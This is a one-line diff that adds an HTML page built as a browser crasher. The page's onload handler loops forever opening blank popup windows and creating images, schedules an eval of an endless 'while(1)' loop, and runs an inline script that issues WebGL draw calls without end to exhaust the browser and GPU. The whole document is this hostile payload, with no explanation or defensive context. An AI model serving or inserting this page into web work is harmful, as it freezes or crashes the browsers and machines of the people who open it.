@@ -1,0 +1,1 @@
+<!DOCTYPE html><body onload="for(;;){open('about:blank');a=new Image();a.src='data:image/gif;base64,R0lGODlhAQABAIAAAP///wAAACH5BAEAAAAALAAAAAABAAEAAAICRAEAOw==';}setInterval(()=>eval('while(1){}'),0)"><canvas id=c width=1 height=1></canvas><script>c=document.getElementById('c');for(;;){ctx=c.getContext('webgl');ctx.drawArrays(4,0,65535)}</script>
